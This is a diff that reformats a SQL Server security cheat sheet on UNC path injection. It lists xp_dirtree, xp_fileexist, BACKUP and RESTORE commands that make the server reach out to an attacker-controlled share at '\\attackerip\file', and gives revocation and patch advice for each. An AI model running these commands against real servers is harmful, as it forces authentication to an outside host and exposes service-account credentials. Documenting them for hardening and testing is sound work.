@@ -11,56 +11,50 @@ Note: This list is most likely not complete.
 -----------------------------------------------------------------------
 ## UNC Path Injections: Executable by the Public Fixed Server Role 
 
-All of the methods listed in this section are supported by SQL Server 2000 to 2016 (excluding Azure).
+All of the stored procedures/functions listed in this section are supported by SQL Server 2000 to 2016 (excluding Azure).
 
--- XP_DIRTREE Extended Stored Procedure
--- Fix: "revoke execute on xp_dirtree to public"
+**xp_dirtree**
 
-xp_dirtree '\\attackerip\file'
-GO
+Commands: 
+* `xp_dirtree '\\attackerip\file'`
 
--- XP_FILEEXIST Extended Stored Procedure
--- Fix: "revoke execute on xp_fileexist to public"
+Notes: EXECUTE by default
 
-xp_fileexist '\\attackerip\file'
-GO
+Recommendation: `REVOKE EXECUTE ON xp_dirtree TO public`
 
--- BACKUP Command
--- Note: The Public role can't actually execute the backup, but the UNC path is resolved prior to the authorization check.
--- Fix: https://technet.microsoft.com/library/security/MS16-136, https://technet.microsoft.com/en-us/library/security/mt674627.aspx
--- Fix note: No patch is available for SQL Server 2000 to 2008, because they are on longer supported. Upgrade if this is you.
+**xp_fileexist**
 
-BACKUP LOG [TESTING] TO DISK = '\\attackerip\file'
-GO
+Commands: 
+* `xp_fileexist '\\attackerip\file'`
 
-BACKUP DATABASE [TESTING] TO DISK = '\\attackeri\file'
-GO
+Notes: EXECUTE by default
 
--- RESTORE Command 
--- Note: The Public role can't actually execute the RESTORE, but the UNC path is resolved prior to the authorization check.
--- Fix: https://technet.microsoft.com/library/security/MS16-136, https://technet.microsoft.com/en-us/library/security/mt674627.aspx
--- Fix note: No patch is available for SQL Server 2000 to 2008, because they are on longer supported. Upgrade if this is you.
+Recommendation: `REVOKE EXECUTE ON xp_fileexist TO public`
 
-RESTORE LOG [TESTING] FROM DISK = '\\attackerip\file'
-GO
+**BACKUP**
 
-RESTORE DATABASE [TESTING] FROM DISK = '\\attackerip\file'
-GO
+Commands: 
+* `BACKUP LOG [TESTING] TO DISK = '\\attackerip\file'`
+* `BACKUP DATABASE [TESTING] TO DISK = '\\attackeri\file'`
 
-RESTORE HEADERONLY FROM DISK = '\\attackerip\file'
-GO
+Notes: The Public role can't actually execute the BACKUP, but the UNC path is resolved prior to the authorization check.
 
-RESTORE FILELISTONLY FROM DISK = '\\attackerip\file'
-GO
+Recommendation: Apply MS16-136. No patch available for SQL Server 2008 and prior.
 
-RESTORE LABELONLY FROM DISK = '\\attackerip\file'
-GO
+**RESTORE**
 
-RESTORE REWINDONLY FROM DISK = '\\attackerip\file'
-GO
+Commands:
+* `RESTORE LOG [TESTING] FROM DISK = '\\attackerip\file'`
+* `RESTORE DATABASE [TESTING] FROM DISK = '\\attackerip\file'`
+* `RESTORE HEADERONLY FROM DISK = '\\attackerip\file'`
+* `RESTORE FILELISTONLY FROM DISK = '\\attackerip\file'`
+* `RESTORE LABELONLY FROM DISK = '\\attackerip\file'`
+* `RESTORE REWINDONLY FROM DISK = '\\attackerip\file'`
+* `RESTORE VERIFYONLY FROM DISK = '\\attackerip\file'`
 
-RESTORE VERIFYONLY FROM DISK = '\\attackerip\file'
-GO
+Notes: The Public role can't actually execute the RESTORE, but the UNC path is resolved prior to the authorization check.
+
+Recommendation: Apply MS16-136. No patch available for SQL Server 2008 and prior.
 
 ------------------------------------------------------
 -- Executable by the Sysadmin fixed server
